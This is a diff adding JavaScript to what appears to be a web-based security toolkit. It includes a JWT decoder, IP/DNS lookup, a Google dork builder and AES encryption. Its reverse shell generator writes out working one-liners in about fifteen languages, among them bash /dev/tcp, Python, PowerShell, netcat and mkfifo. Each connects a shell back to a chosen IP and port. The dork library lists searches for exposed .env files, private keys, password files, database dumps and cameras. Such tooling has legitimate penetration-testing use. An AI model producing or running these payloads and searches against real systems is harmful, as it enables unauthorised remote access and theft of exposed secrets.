+  row.appendChild(lab);
+  row.appendChild(val);
+  return row;
+}
+function makeMetaRowNodes(label, ...nodes) {
+  const row = document.createElement('div');
+  row.className = 'meta-row';
+  const lab = document.createElement('span');
+  lab.className = 'meta-label';
+  lab.textContent = label;
+  const val = document.createElement('span');
+  val.className = 'meta-val';
+  for (const n of nodes) { if (n) val.appendChild(n); }
+  row.appendChild(lab);
+  row.appendChild(val);
+  return row;
+}
+function tsToUtc(ts) {
+  if (typeof ts !== 'number' || !Number.isFinite(ts)) return null;
+  return new Date(ts * 1000).toUTCString();
+}
+function prettyJson(obj) {
+  return JSON.stringify(obj, null, 2);
+}
+let jwtTimer = null;
+function jwtClearTimer() { if (jwtTimer) { clearInterval(jwtTimer); jwtTimer = null; } }
+
+function jwtResetMeta() {
+  const hc = $('jwtHeaderClaims'), tc = $('jwtTokenClaims'), aw = $('jwtAlgWarning');
+  clearChildren(hc); clearChildren(tc); clearChildren(aw);
+  hc.appendChild(makeMuted('Header claims appear here after decoding.'));
+  tc.appendChild(makeMuted('Issued At, Not Before, and Expiry appear here after decoding.'));
+  aw.appendChild(makeMuted('Algorithm warnings appear here after decoding.'));
+}
+
+$('jwtDecodeBtn').addEventListener('click', () => {
+  const token = $('jwtInput').value.trim();
+  const status = $('jwtStatus');
+  $('jwtHeader').textContent = '—';
+  $('jwtPayload').textContent = '—';
+  $('jwtSig').textContent = '—';
+  clearChildren(status);
+  jwtResetMeta();
+  jwtClearTimer();
+  if (!token) {
+    status.appendChild(makeBadge('warn', 'Enter a JWT'));
+    status.appendChild(document.createTextNode(' Paste a JWT token above and click Decode.'));
+    return;
+  }
+  const parts = token.split('.');
+  if (parts.length < 2) {
+    status.appendChild(makeBadge('err', 'Invalid JWT'));
+    status.appendChild(document.createTextNode(' Expected 3 parts separated by "."'));
+    return;
+  }
+  let header = null, payload = null;
+  try {
+    header = JSON.parse(b64urlDecode(parts[0]));
+    $('jwtHeader').textContent = prettyJson(header);
+  } catch { $('jwtHeader').textContent = 'Could not decode header (invalid Base64URL/JSON)'; }
+  try {
+    payload = JSON.parse(b64urlDecode(parts[1]));
+    $('jwtPayload').textContent = prettyJson(payload);
+  } catch { $('jwtPayload').textContent = 'Could not decode payload (invalid Base64URL/JSON)'; }
+  $('jwtSig').textContent = parts[2] || '(no signature)';
+
+  // Header claims: alg, kid, crit
+  if (header) {
+    const hc = $('jwtHeaderClaims');
+    clearChildren(hc);
+    hc.appendChild(makeMetaRow('Algorithm (alg)', String(header.alg || '—')));
+    hc.appendChild(makeMetaRow('Key ID (kid)', header.kid != null ? String(header.kid) : '—'));
+    if (header.crit) {
+      const critVals = Array.isArray(header.crit) ? header.crit.join(', ') : String(header.crit);
+      hc.appendChild(makeMetaRow('Critical (crit)', critVals));
+    } else {
+      hc.appendChild(makeMetaRow('Critical (crit)', '—'));
+    }
+  }
+
+  // Algorithm warning for alg:none
+  if (header && String(header.alg).toLowerCase() === 'none') {
+    const aw = $('jwtAlgWarning');
+    clearChildren(aw);
+    const warn = document.createElement('div');
+    warn.className = 'jwt-none-warn';
+    warn.textContent = 'ALG:NONE — Token accepts no signature. This is a critical vulnerability.';
+    aw.appendChild(warn);
+  }
+
+  // Token claims: iat, nbf, exp with live countdown
+  if (payload) {
+    const tc = $('jwtTokenClaims');
+    clearChildren(tc);
+
+    // Issued At (iat)
+    if (payload.iat != null && typeof payload.iat === 'number') {
+      const iatUtc = tsToUtc(payload.iat);
+      const iatDate = new Date(payload.iat * 1000);
+      const now = Date.now();
+      const badge = makeBadge(now >= iatDate.getTime() ? 'ok' : 'warn', now >= iatDate.getTime() ? 'VALID' : 'FUTURE');
+      tc.appendChild(makeMetaRowNodes('Issued At (iat)', document.createTextNode(iatUtc + ' '), badge));
+    } else {
+      tc.appendChild(makeMetaRow('Issued At (iat)', '—'));
+    }
+
+    // Not Before (nbf)
+    if (payload.nbf != null && typeof payload.nbf === 'number') {
+      const nbfUtc = tsToUtc(payload.nbf);
+      const nbfDate = new Date(payload.nbf * 1000);
+      const now = Date.now();
+      const badge = makeBadge(now >= nbfDate.getTime() ? 'ok' : 'warn', now >= nbfDate.getTime() ? 'VALID' : 'FUTURE');
+      tc.appendChild(makeMetaRowNodes('Not Before (nbf)', document.createTextNode(nbfUtc + ' '), badge));
+    } else {
+      tc.appendChild(makeMetaRow('Not Before (nbf)', '—'));
+    }
+
+    // Expiry (exp) with live countdown
+    if (payload.exp != null && typeof payload.exp === 'number') {
+      const expDate = new Date(payload.exp * 1000);
+      const countdown = document.createElement('span');
+      countdown.id = 'jwtCountdown';
+      tc.appendChild(makeMetaRowNodes('Expiry (exp)', document.createTextNode(expDate.toUTCString() + ' '), countdown));
+      const updateCountdown = () => {
+        const diff = expDate.getTime() - Date.now();
+        clearChildren(countdown);
+        if (diff <= 0) {
+          const mins = Math.floor(Math.abs(diff) / 60000);
+          const secs = Math.floor((Math.abs(diff) % 60000) / 1000);
+          countdown.appendChild(makeBadge('err', 'EXPIRED'));
+          countdown.appendChild(document.createTextNode(' Expired ' + mins + ' minute' + (mins !== 1 ? 's' : '') + ' ' + secs + ' second' + (secs !== 1 ? 's' : '') + ' ago'));
+        } else {
+          const mins = Math.floor(diff / 60000);
+          const secs = Math.floor((diff % 60000) / 1000);
+          countdown.appendChild(makeBadge('ok', 'VALID'));
+          countdown.appendChild(document.createTextNode(' Expires in ' + mins + ' minute' + (mins !== 1 ? 's' : '') + ' ' + secs + ' second' + (secs !== 1 ? 's' : '')));
+        }
+      };
+      updateCountdown();
+      jwtTimer = setInterval(updateCountdown, 1000);
+    } else {
+      const badge = makeBadge('warn', 'NO EXP');
+      tc.appendChild(makeMetaRowNodes('Expiry (exp)', badge, document.createTextNode(' Token has no exp claim.')));
+    }
+  }
+
+  status.appendChild(makeBadge('ok', 'Decoded'));
+  status.appendChild(document.createTextNode(' Signature not verified.'));
+});
+$('jwtClear').addEventListener('click', () => {
+  $('jwtInput').value='';
+  $('jwtHeader').textContent='—';
+  $('jwtPayload').textContent='—';
+  $('jwtSig').textContent='—';
+  clearChildren($('jwtStatus'));
+  jwtResetMeta();
+  jwtClearTimer();
+});
+$('jwtCopyHeader').addEventListener('click', async () => { const ok = await copyText($('jwtHeader').textContent); toast(ok?'Copied!':'Failed'); });
+$('jwtCopyPayload').addEventListener('click', async () => { const ok = await copyText($('jwtPayload').textContent); toast(ok?'Copied!':'Failed'); });
+
+/* ============================================================
+   4. REVERSE SHELL GENERATOR
+   ============================================================ */
+const rsTemplates = {
+  bash: (ip,p) => `bash -i >& /dev/tcp/${ip}/${p} 0>&1`,
+  python: (ip,p) => `python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("${ip}",${p}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'`,
+  php: (ip,p) => `php -r '$sock=fsockopen("${ip}",${p});exec("/bin/sh -i <&3 >&3 2>&3");'`,
+  powershell: (ip,p) => `powershell -NoP -NonI -W Hidden -Exec Bypass -Command "$client = New-Object System.Net.Sockets.TCPClient('${ip}',${p});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{{0}};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){{;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()}};$client.Close()"`,
+  netcat: (ip,p) => `nc -e /bin/sh ${ip} ${p}\n# Alt (no -e): rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ${ip} ${p} >/tmp/f`,
+  ruby: (ip,p) => `ruby -rsocket -e 'exit if fork;c=TCPSocket.new("${ip}","${p}");while(cmd=c.gets);IO.popen(cmd,"r"){{|io|c.print io.read}} end'`,
+  perl: (ip,p) => `perl -e 'use Socket;$i="${ip}";$p=${p};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){{open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");}};'`,
+  nodejs: (ip,p) => `require('child_process').exec('bash -i >& /dev/tcp/${ip}/${p} 0>&1')`,
+  java: (ip,p) => `java -rsc 'import java.io.*;import java.net.*;public class R{{public static void main(String[] a)throws Exception{{Socket s=new Socket("${ip}",${p});Process p=Runtime.getRuntime().exec("/bin/sh -i");new Thread(()->{{try{{var is=s.getInputStream();var os=s.getOutputStream();var pi=p.getInputStream();var po=p.getOutputStream();int c;while((c=is.read())>=0)po.write(c);po.flush();}}catch(Exception e){{}}}}).start();int c;while((c=pi.read())>=0)os.write(c);os.flush();}}}}' R`,
+  lua: (ip,p) => `lua -e 'require("socket");require("os");local s=socket.tcp();s:connect("${ip}",${p});local t={client=s};local f=loadstring("local t=...;while true do local x,i,j=t.client:receive();if x==nil then break end;local p=io.popen(x);local o=p:read("*a");t.client:send(o);end");f(t)'`,
+  socat: (ip,p) => `socat TCP:${ip}:${p} EXEC:'bash -li',pty,stderr,setsid,sigint,sane`,
+  busybox: (ip,p) => `busybox nc ${ip} ${p} -e /bin/sh`,
+  openssl: (ip,p) => `# On attacker: openssl req -x509 -newkey rsa:4096 -keyout key.pem -out cert.pem -days 365 -nodes\n#   openssl s_server -quiet -key key.pem -cert cert.pem -port ${p}\n# On target:\nopenssl s_client -quiet -connect ${ip}:${p} | /bin/bash 2>&1 | openssl s_client -quiet -connect ${ip}:${p}`,
+  golang: (ip,p) => `echo 'package main;import("os/exec";"net");func main(){{c,_:=net.Dial("tcp","${ip}:${p}");cmd:=exec.Command("/bin/sh","-i");cmd.Stdin=c;cmd.Stdout=c;cmd.Stderr=c;cmd.Run()}}' > /tmp/r.go && go run /tmp/r.go`,
+  zsh: (ip,p) => `zsh -c 'exec 0<>/dev/tcp/${ip}/${p} && exec 1>&0 && exec 2>&0 && /bin/sh -i'`,
+  mkfifo: (ip,p) => `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ${ip} ${p} >/tmp/f`,
+};
+function validPort(v) { const n = parseInt(v, 10); return Number.isFinite(n) && n > 0 && n <= 65535 && String(n) === v; }
+$('rsGen').addEventListener('click', () => {
+  const lang = $('rsLang').value;
+  const ip = $('rsIp').value.trim() || '10.0.0.1';
+  const port = $('rsPort').value.trim() || '4444';
+  if (!isIp(ip)) { $('rsOutput').textContent = 'Error: Invalid IP address. Use a valid IPv4 like 10.0.0.1'; return; }
+  if (!validPort(port)) { $('rsOutput').textContent = 'Error: Invalid port. Must be 1-65535.'; return; }
+  const cmd = rsTemplates[lang](ip, port);
+  $('rsOutput').textContent = cmd;
+});
+$('rsCopy').addEventListener('click', async () => {
+  const v = $('rsOutput').textContent;
+  if (!v || v==='—') { toast('Nothing to copy'); return; }
+  const ok = await copyText(v);
+  toast(ok ? 'Copied!' : 'Copy failed');
+});
+// Generate a default on load
+$('rsGen').click();
+
+/* ============================================================
+   5. IP / DNS LOOKUP
+   ============================================================ */
+function isIp(v) { return /^\d{1,3}(\.\d{1,3}){3}$/.test(v) && v.split('.').every(n => +n >= 0 && +n <= 255); }
+function isDomain(v) { return /^[a-zA-Z0-9-]+(\.[a-zA-Z0-9-]+)+$/.test(v); }
+
+function setStatusEl(el, ...nodes) {
+  clearChildren(el);
+  for (const n of nodes) { if (n) el.appendChild(n); }
+}
+function makeSpinner(text) {
+  const wrap = document.createElement('span');
+  const sp = document.createElement('span');
+  sp.className = 'spinner';
+  wrap.appendChild(sp);
+  if (text) { wrap.appendChild(document.createTextNode(' ' + text)); }
+  return wrap;
+}
+function setStatusSpinner(text) { setStatusEl($('lookupStatus'), makeSpinner(text)); }
+function setStatusBadge(cls, badgeText, suffix) {
+  const b = makeBadge(cls, badgeText);
+  if (suffix) setStatusEl($('lookupStatus'), b, document.createTextNode(' ' + suffix));
+  else setStatusEl($('lookupStatus'), b);
+}
+function setStatusEmpty(badgeText, hint) {
+  const b = makeBadge('warn', badgeText);
+  setStatusEl($('lookupStatus'), b, document.createTextNode(' ' + hint));
+}
+function renderTableSafe(rows) {
+  const table = document.createElement('table');
+  table.className = 'results';
+  const tbody = document.createElement('tbody');
+  rows.forEach(r => {
+    const tr = document.createElement('tr');
+    const th = document.createElement('th');
+    th.textContent = r[0];
+    const td = document.createElement('td');
+    td.textContent = r[1];
+    tr.appendChild(th); tr.appendChild(td); tbody.appendChild(tr);
+  });
+  table.appendChild(tbody);
+  return table;
+}
+function renderLookupResults(rows) {
+  const el = $('lookupResults');
+  clearChildren(el);
+  el.appendChild(renderTableSafe(rows));
+}
+
+// Fetch with sequential fallback
+async function fetchWithFallback(urls, options = {}, timeoutMs = 6000) {
+  for (const url of urls) {
+    try {
+      const ctrl = new AbortController();
+      const timer = setTimeout(() => ctrl.abort(), timeoutMs);
+      const res = await fetch(url, { ...options, signal: ctrl.signal });
+      clearTimeout(timer);
+      if (!res.ok) throw new Error(`HTTP ${res.status}`);
+      return await res.json();
+    } catch (e) {
+      console.warn(`Failed: ${url} — ${e.message}`);
+      continue;
+    }
+  }
+  throw new Error('All endpoints failed');
+}
+
+async function lookupIp(ip) {
+  setStatusSpinner('Looking up IP ' + ip + '...');
+  const urls = [
+    `https://ip-api.com/json/${encodeURIComponent(ip)}?fields=status,message,country,countryCode,regionName,city,zip,lat,lon,timezone,isp,org,as,query`,
+    `https://ipinfo.io/${encodeURIComponent(ip)}/json`,
+    `https://ipapi.co/${encodeURIComponent(ip)}/json/`,
+  ];
+  try {
+    const data = await fetchWithFallback(urls);
+    let rows = [];
+    if (data.status === 'success') {
+      rows = [
+        ['IP', data.query], ['Country', `${data.country} (${data.countryCode})`],
+        ['Region', data.regionName], ['City', data.city], ['ZIP', data.zip],
+        ['Latitude', data.lat], ['Longitude', data.lon], ['Timezone', data.timezone],
+        ['ISP', data.isp], ['Organization', data.org], ['AS', data.as],
+      ];
+    } else if (data.ip) {
+      rows = [
+        ['IP', data.ip],
+        ['Country', data.country || data.country_name || '—'],
+        ['Region', data.region || data.region_name || '—'],
+        ['City', data.city || '—'],
+        ['ZIP', data.postal || data.zip || '—'],
+        ['Latitude', data.loc ? data.loc.split(',')[0] : (data.latitude || '—')],
+        ['Longitude', data.loc ? data.loc.split(',')[1] : (data.longitude || '—')],
+        ['Timezone', data.timezone || '—'],
+        ['ISP', data.org || data.isp || '—'],
+        ['Organization', data.org || '—'],
+        ['AS', data.asn || '—'],
+      ];
+    } else {
+      throw new Error('Unknown response format');
+    }
+    renderLookupResults(rows);
+    $('lookupCopy').style.display = '';
+    setStatusBadge('ok', 'Done');
+  } catch (e) {
+    setStatusBadge('err', 'Error', e.message + '. (All IP services may be unreachable.)');
+  }
+}
+
+async function lookupDomain(domain) {
+  setStatusSpinner('Resolving DNS for ' + domain + '...');
+  const types = ['A', 'AAAA', 'MX', 'NS', 'TXT', 'CAA', 'SOA', 'SRV'];
+  const dnsEndpoints = [
+    (name, type) => `https://dns.google/resolve?name=${encodeURIComponent(name)}&type=${type}`,
+    (name, type) => `https://cloudflare-dns.com/dns-query?name=${encodeURIComponent(name)}&type=${type}`,
+    (name, type) => `https://dns.quad9.net:5053/dns-query?name=${encodeURIComponent(name)}&type=${type}`,
+  ];
+
+  const rows = [];
+  try {
+    for (const t of types) {
+      let resolved = false;
+      for (const urlBuilder of dnsEndpoints) {
+        try {
+          const data = await fetchWithFallback(
+            [urlBuilder(domain, t)],
+            { headers: { 'Accept': 'application/dns-json' } },
+            5000
+          );
+          const answers = (data.Answer || []).map(a => a.data).join(', ') || '—';
+          rows.push([t, answers]);
+          resolved = true;
+          break;
+        } catch (e) {
+          continue;
+        }
+      }
+      if (!resolved) {
+        rows.push([t, 'error: all DoH servers failed']);
+      }
+    }
+    renderLookupResults(rows);
+    $('lookupCopy').style.display = '';
+    setStatusBadge('ok', 'Done');
+  } catch (e) {
+    setStatusBadge('err', 'Error', e.message);
+  }
+}
+
+$('lookupInput').addEventListener('keydown', e => { if (e.key === 'Enter') { e.preventDefault(); $('lookupBtn').click(); } });
+$('lookupBtn').addEventListener('click', () => {
+  const v = $('lookupInput').value.trim();
+  if (!v) { setStatusEmpty('Enter an IP or domain', 'Enter an IP address or domain name above, then click Lookup.'); return; }
+  if (isIp(v)) lookupIp(v);
+  else if (isDomain(v)) lookupDomain(v);
+  else setStatusBadge('err', 'Invalid input', 'Not a valid IP or domain.');
+});
+$('lookupCopy').addEventListener('click', async () => {
+  const text = $('lookupResults').innerText;
+  if (!text.trim()) { toast('Nothing to copy'); return; }
+  toast(await copyText(text) ? 'Copied!' : 'Copy failed');
+});
+
+$('lookupMyIp').addEventListener('click', async () => {
+  setStatusSpinner('Fetching your public IP...');
+  const urls = [
+    'https://api.ipify.org?format=json',
+    'https://ipapi.co/json/',
+    'https://ipwho.is/',
+  ];
+  try {
+    const data = await fetchWithFallback(urls);
+    const ip = data.ip || data.ip_address || null;
+    if (!ip) throw new Error('Could not extract IP from response');
+    $('lookupInput').value = ip;
+    lookupIp(ip);
+  } catch (e) {
+    setStatusBadge('err', 'Error', 'Could not fetch public IP: ' + e.message);
+  }
+});
+
+/* ============================================================
+   6. GOOGLE DORK BUILDER
+   ============================================================ */
+const dorkLibrary = [
+  { category: "Directory Listings", title: "Open directory index", dork: 'intitle:"index of"' },
+  { category: "Directory Listings", title: "Parent directory", dork: 'intitle:"index of" "parent directory"' },
+  { category: "Directory Listings", title: "Apache directory listing", dork: 'intitle:"index of" "server at"' },
+  { category: "Directory Listings", title: "IIS directory listing", dork: 'intitle:"index of" "iis"' },
+  { category: "Directory Listings", title: "Exposed /backup folders", dork: 'intitle:"index of" "/backup"' },
+  { category: "Directory Listings", title: "Exposed /uploads folders", dork: 'intitle:"index of" "/uploads"' },
+  { category: "Directory Listings", title: "Exposed /admin folders", dork: 'intitle:"index of" "/admin"' },
+  { category: "Directory Listings", title: "Exposed /log folders", dork: 'intitle:"index of" "/logs"' },
+  { category: "Configuration Files", title: "Environment (.env)", dork: 'filetype:env "DB_PASSWORD"' },
+  { category: "Configuration Files", title: "Laravel .env", dork: 'filetype:env "APP_ENV"' },
+  { category: "Configuration Files", title: "Django settings.py", dork: 'filetype:py intext:"SECRET_KEY"' },
+  { category: "Configuration Files", title: "wp-config.php backup", dork: 'filetype:txt inurl:wp-config' },
+  { category: "Configuration Files", title: "php.ini exposed", dork: 'filetype:ini inurl:php.ini' },
+  { category: "Configuration Files", title: "JSON config with password", dork: 'filetype:json "password"' },
+  { category: "Configuration Files", title: "YAML config with secret", dork: 'filetype:yml "password"' },
+  { category: "Configuration Files", title: "Docker compose files", dork: 'filetype:yml inurl:docker-compose' },
+  { category: "Configuration Files", title: "Web.config (IIS)", dork: 'filetype:config inurl:web.config' },
+  { category: "Configuration Files", title: ".htpasswd files", dork: 'filetype:htpasswd' },
+  { category: "Configuration Files", title: ".htaccess exposed", dork: 'filetype:htaccess' },
+  { category: "Configuration Files", title: "robots.txt with paths", dork: 'inurl:robots.txt filetype:txt' },
+  { category: "Database & Backups", title: "SQL dump", dork: 'filetype:sql "INSERT INTO"' },
+  { category: "Database & Backups", title: "MySQL connection leak", dork: 'filetype:sql "mysql_connect"' },
+  { category: "Database & Backups", title: "phpMyAdmin export", dork: 'filetype:sql "phpMyAdmin"' },
+  { category: "Database & Backups", title: "Backup .bak", dork: 'filetype:bak inurl:backup' },
+  { category: "Database & Backups", title: "Backup .zip", dork: 'filetype:zip inurl:backup' },
+  { category: "Database & Backups", title: "Backup .tar.gz", dork: 'filetype:gz inurl:backup' },
+  { category: "Database & Backups", title: "WordPress DB backup", dork: 'filetype:sql inurl:wp-content' },
+  { category: "Database & Backups", title: "Exposed .mdb (Access)", dork: 'filetype:mdb inurl:database' },
+  { category: "Login Panels", title: "Admin login", dork: 'intitle:"admin" inurl:login' },
+  { category: "Login Panels", title: "phpMyAdmin", dork: 'intitle:phpMyAdmin' },
+  { category: "Login Panels", title: "cPanel", dork: 'inurl:2082 intitle:Login' },
+  { category: "Login Panels", title: "WHM", dork: 'inurl:2086 intitle:WHM' },
+  { category: "Login Panels", title: "WordPress login", dork: 'inurl:wp-login.php' },
+  { category: "Login Panels", title: "Magento admin", dork: 'inurl:admin intitle:"Magento"' },
+  { category: "Login Panels", title: "Jenkins", dork: 'intitle:"Dashboard [Jenkins]"' },
+  { category: "Login Panels", title: "Tomcat Manager", dork: 'intitle:"Tomcat Manager Application"' },
+  { category: "Login Panels", title: "Webmin", dork: 'inurl:10000 intitle:Webmin' },
+  { category: "Login Panels", title: "Joomla administrator", dork: 'inurl:administrator intitle:Joomla' },
+  { category: "Login Panels", title: "Drupal login", dork: 'inurl:user/login intitle:"Log in"' },
+  { category: "Sensitive Info", title: "Email lists in Excel", dork: 'filetype:xls inurl:"email.xls"' },
+  { category: "Sensitive Info", title: "Password files", dork: 'filetype:txt "password"' },
+  { category: "Sensitive Info", title: "Confidential PDFs", dork: 'filetype:pdf "confidential"' },
+  { category: "Sensitive Info", title: "Internal use only", dork: 'filetype:pdf "internal use only"' },
+  { category: "Sensitive Info", title: "SSH private keys", dork: 'filetype:pem "PRIVATE KEY"' },
+  { category: "Sensitive Info", title: "VPN config (.ovpn)", dork: 'filetype:ovpn "remote"' },
+  { category: "Sensitive Info", title: "Salary / HR docs", dork: 'filetype:xls intext:"salary"' },
+  { category: "Sensitive Info", title: "API keys in text", dork: 'filetype:txt intext:"api_key"' },
+  { category: "IoT & Cameras", title: "Webcam feeds", dork: 'inurl:"viewerframe?mode=motion"' },
+  { category: "IoT & Cameras", title: "Network printers", dork: 'inurl:"hp/device/this.LCDispatcher"' },
+  { category: "IoT & Cameras", title: "CCTV panels", dork: 'inurl:"/cgi-bin/" intitle:"Network Camera"' },
+  { category: "IoT & Cameras", title: "Hikvision DVR", dork: 'intitle:"Hikvision" inurl:"login"' },
+  { category: "IoT & Cameras", title: "Router config", dork: 'intitle:"status" inurl:"/cgi-bin/"' },
+  { category: "IoT & Cameras", title: "Axis cameras", dork: 'inurl:"view/view.shtml"' },
+  { category: "Server Info", title: "Apache server-status", dork: 'intitle:"Apache Status"' },
+  { category: "Server Info", title: "phpinfo()", dork: 'intitle:"phpinfo()"' },
+  { category: "Server Info", title: "Error logs", dork: 'filetype:log intext:"error"' },
+  { category: "Server Info", title: "MySQL error", dork: 'intext:"mysql_fetch_array"' },
+  { category: "Server Info", title: "PHP errors/warnings", dork: 'intext:"Warning: include("' },
+  { category: "Server Info", title: "Stack traces", dork: 'intext:"Stack trace:"' },
+  { category: "Vulnerabilities", title: "Exposed .git folder", dork: 'intitle:"index of" ".git"' },
+  { category: "Vulnerabilities", title: "Exposed .svn folder", dork: 'intitle:"index of" ".svn"' },
+  { category: "Vulnerabilities", title: "WordPress wp-content listing", dork: 'intitle:"index of" wp-content' },
+  { category: "Vulnerabilities", title: "Jenkins script console", dork: 'inurl:"/script" intitle:Jenkins' },
+  { category: "Vulnerabilities", title: "JBoss JMX console", dork: 'inurl:"/jmx-console/"' },
+  { category: "Exposed Services", title: "Elasticsearch", dork: 'intitle:"Elasticsearch" inurl:9200' },
+  { category: "Exposed Services", title: "Kibana dashboard", dork: 'intitle:"Kibana" inurl:5601' },
+  { category: "Exposed Services", title: "Grafana", dork: 'intitle:"Grafana"' },
+  { category: "Exposed Services", title: "RabbitMQ management", dork: 'intitle:"RabbitMQ Management"' },
+  { category: "Exposed Services", title: "Mongo Express", dork: 'intitle:"Mongo Express"' },
+  { category: "Recon", title: "Sitemap.xml", dork: 'inurl:sitemap.xml filetype:xml' },
+  { category: "Recon", title: "Crossdomain.xml", dork: 'inurl:crossdomain.xml' },
+  { category: "Recon", title: "Subdomain enumeration helper", dork: 'site:*.target.com -www' },
+  { category: "Misc", title: "Open FTP servers", dork: 'intitle:"index of" "ftp"' },
+  { category: "Misc", title: "WebDAV enabled", dork: 'inurl:"/webdav/"' },
+  { category: "Misc", title: "phpSysInfo", dork: 'intitle:phpSysInfo' },
+  { category: "Misc", title: "Adminer database tool", dork: 'intitle:Adminer' },
+  { category: "Misc", title: "Test pages left open", dork: 'intitle:"Test Page for Apache"' }
+];
+
+const dorkFields = ['dorkSite','dorkIntitle','dorkInurl','dorkIntext','dorkFiletype','dorkKeyword'];
+let dorkFromFree = false, dorkFromFields = false;
+
+function dorkBuild() {
+  const parts = [];
+  const s = $('dorkSite').value.trim(), it = $('dorkIntitle').value.trim(),
+        iu = $('dorkInurl').value.trim(), ix = $('dorkIntext').value.trim(),
+        ft = $('dorkFiletype').value.trim(), kw = $('dorkKeyword').value.trim();
+  if (s) parts.push(`site:${s}`);
+  if (it) parts.push(`intitle:${it}`);
+  if (iu) parts.push(`inurl:${iu}`);
+  if (ix) parts.push(`intext:${ix}`);
+  if (ft) parts.push(`filetype:${ft}`);
+  if (kw) parts.push(kw);
+  return parts.join(' ').replace(/\s+/g,' ').trim();
+}
+function dorkUpdateFromFields() {
+  if (dorkFromFree) return;
+  dorkFromFields = true;
+  const q = dorkBuild();
+  $('dorkFreeform').value = q;
+  $('dorkPreview').textContent = q || '(empty query)';
+  dorkFromFields = false;
+}
+function dorkParseFreeform(query) {
+  const patterns = { site:/(?:^|\s)site:("[^"]+"|\S+)/i, intitle:/(?:^|\s)intitle:("[^"]+"|\S+)/i, inurl:/(?:^|\s)inurl:("[^"]+"|\S+)/i, intext:/(?:^|\s)intext:("[^"]+"|\S+)/i, filetype:/(?:^|\s)filetype:("[^"]+"|\S+)/i };
+  const map = { site:'dorkSite', intitle:'dorkIntitle', inurl:'dorkInurl', intext:'dorkIntext', filetype:'dorkFiletype' };
+  let remaining = query;
+  Object.keys(map).forEach(k => $(map[k]).value = '');
+  Object.keys(patterns).forEach(k => {
+    const m = remaining.match(patterns[k]);
+    if (m) { $(map[k]).value = m[1]; remaining = remaining.replace(m[0], ' '); }
+  });
+  $('dorkKeyword').value = remaining.replace(/\s+/g,' ').trim();
+}
+function dorkUpdateFromFree() {
+  if (dorkFromFields) return;
+  dorkFromFree = true;
+  const q = $('dorkFreeform').value.trim();
+  dorkParseFreeform(q);
+  $('dorkPreview').textContent = q || '(empty query)';
+  dorkFromFree = false;
+}
+dorkFields.forEach(id => $(id).addEventListener('input', dorkUpdateFromFields));
+$('dorkFreeform').addEventListener('input', dorkUpdateFromFree);
+
+$('dorkSearchBtn').addEventListener('click', () => {
+  const q = $('dorkFreeform').value.trim();
+  if (!q) { toast('Build a query first'); return; }
+  window.open(`https://www.google.com/search?q=${encodeURIComponent(q)}`, '_blank', 'noopener,noreferrer');
+});
+$('dorkCopyBtn').addEventListener('click', async () => {
+  const q = $('dorkFreeform').value.trim();
+  if (!q) { toast('Nothing to copy'); return; }
+  const ok = await copyText(q);
+  toast(ok ? 'Copied!' : 'Copy failed');
+});
+$('dorkClearBtn').addEventListener('click', () => {
+  dorkFields.forEach(id => $(id).value = '');
+  $('dorkFreeform').value = '';
+  $('dorkPreview').textContent = '(empty query)';
+});
+
+function renderDorkLibrary(filter = '') {
+  const norm = filter.toLowerCase().trim();
+  const filtered = dorkLibrary.filter(i =>
+    i.title.toLowerCase().includes(norm) || i.dork.toLowerCase().includes(norm) || i.category.toLowerCase().includes(norm));
+  const grouped = {};
+  filtered.forEach(i => { (grouped[i.category] = grouped[i.category] || []).push(i); });
+  const c = $('dorkLibrary');
+  c.innerHTML = '';
+  Object.keys(grouped).forEach(cat => {
+    const h = document.createElement('div'); h.className = 'dork-cat'; h.textContent = cat; c.appendChild(h);
+    grouped[cat].forEach(item => {
+      const d = document.createElement('div'); d.className = 'dork-item';
+      d.innerHTML = `<div class="dtitle">${escapeHtml(item.title)}</div><div class="dquery">${escapeHtml(item.dork)}</div>`;
+      d.addEventListener('click', () => { $('dorkFreeform').value = item.dork; dorkUpdateFromFree(); });
+      c.appendChild(d);
+    });
+  });
+  if (filtered.length === 0) { const e = document.createElement('div'); e.className = 'muted'; e.style.fontSize='12px'; e.textContent = 'No matching entries.'; c.appendChild(e); }
+}
+$('dorkSearch').addEventListener('input', e => renderDorkLibrary(e.target.value));
+renderDorkLibrary();
+
+/* ============================================================
+   7. AES ENCRYPT / DECRYPT (Web Crypto, AES-256-GCM)
+   ============================================================ */
+async function deriveAesKey(passphrase, salt) {
+  const enc = new TextEncoder();
+  const baseKey = await crypto.subtle.importKey('raw', enc.encode(passphrase), 'PBKDF2', false, ['deriveKey']);
+  return crypto.subtle.deriveKey(
+    { name: 'PBKDF2', salt, iterations: 150000, hash: 'SHA-256' },
+    baseKey, { name: 'AES-GCM', length: 256 }, false, ['encrypt', 'decrypt']
+  );
+}
+function bufToB64(buf) {
+  const bytes = new Uint8Array(buf);
+  let bin = '';
+  for (const b of bytes) bin += String.fromCharCode(b);
+  return btoa(bin);
+}
+function b64ToBuf(b64) {
+  const bin = atob(b64.trim());
+  const bytes = new Uint8Array(bin.length);
+  for (let i = 0; i < bin.length; i++) bytes[i] = bin.charCodeAt(i);
+  return bytes;
+}
+$('aesGo').addEventListener('click', async () => {
+  const mode = $('aesMode').value;
+  const pass = $('aesPass').value;
+  const input = $('aesInput').value;
+  const out = $('aesOutput');
+  const status = $('aesStatus');
+  clearChildren(status);
+  if (!pass) { status.appendChild(makeBadge('err', 'Passphrase required')); status.appendChild(document.createTextNode(' Enter a passphrase above, then click Encrypt / Decrypt.')); return; }
